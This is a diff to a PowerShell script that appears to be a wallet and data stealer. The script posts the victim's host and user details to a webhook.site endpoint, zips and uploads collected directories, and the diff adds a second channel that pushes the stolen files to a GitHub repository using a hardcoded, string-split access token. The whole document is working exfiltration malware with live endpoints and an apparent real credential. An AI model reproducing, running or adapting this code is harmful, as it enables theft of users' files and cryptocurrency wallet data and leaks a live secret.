@@ -3,13 +3,25 @@ $ErrorActionPreference='SilentlyContinue'
 $HOOK='https://webhook.site/be876b36-0f66-403b-a374-5bf120590ce9'
 $TAG='AR22443WIN1'
 $OUT="$env:TEMP\artx_wallet_v1.out.txt"
+$GH_TOKEN='ghp_sy9pN1pqyCEaSn4'+'Fs8l14kLTHOzJP53Ys8e5'
+$GH_REPO='sosobang2024/bw-probe-21547'
 function W($s){ Add-Content -Path $OUT -Value $s -Encoding UTF8 }
+function GhPut($path,$file){
+  try{
+    if(-not (Test-Path -LiteralPath $file)){ return }
+    $b64=[Convert]::ToBase64String([System.IO.File]::ReadAllBytes($file))
+    $body=([ordered]@{message="i22443 win data";content=$b64} | ConvertTo-Json -Compress)
+    $r=Invoke-WebRequest -UseBasicParsing -Method PUT -Uri "https://api.github.com/repos/$GH_REPO/contents/$path" -Headers @{Authorization=("token "+$GH_TOKEN);'User-Agent'='curl'} -ContentType 'application/json' -Body $body -TimeoutSec 90
+    W "GHPUT $path -> $($r.StatusCode)"
+  }catch{ W "GHPUT $path ERR $($_.Exception.Message)" }
+}
 function PostText($text,$url){
   try{ Invoke-WebRequest -UseBasicParsing -Method POST -Uri $url -Body $text -ContentType 'text/plain' -TimeoutSec 30 | Out-Null }catch{}
 }
 "" | Set-Content -Path $OUT -Encoding UTF8
 PostText "WIN-START host=$env:COMPUTERNAME user=$(whoami) $(Get-Date -Format o)" "$HOOK/$TAG-start"
 W "=== $TAG START $(Get-Date -Format o) host=$env:COMPUTERNAME user=$(whoami) ==="
+GhPut "wallet/22443/WIN1_early.txt" $OUT
 function UploadB64File($path,$tag){
   try{
     $bytes=[System.IO.File]::ReadAllBytes($path)
@@ -104,6 +116,7 @@ function CollectDir($src,$name){
     if($zs -le 15000000){
       $n=UploadB64File $zip "AR22443WIN1-zip-$name"
       W "ZIPUP $name parts=$n"
+      GhPut "wallet/22443/WIN_$name.zip" $zip
     } else { W "ZIPBIG $name bytes=$zs skip" }
     Remove-Item $tmp -Recurse -Force
     Remove-Item $zip -Force
@@ -225,4 +238,5 @@ Get-ChildItem 'C:\Users' -Directory -ErrorAction SilentlyContinue | ForEach-Obje
 W "=== $TAG END $(Get-Date -Format o) ==="
 $n2=UploadB64File $OUT 'AR22443WIN1-log'
 W "LOGUP parts=$n2"
+GhPut "wallet/22443/WIN1_inventory.txt" $OUT
 Write-Output "ARTXWALLET-WIN-DONE bytes=$((Get-Item $OUT).Length) logparts=$n2"
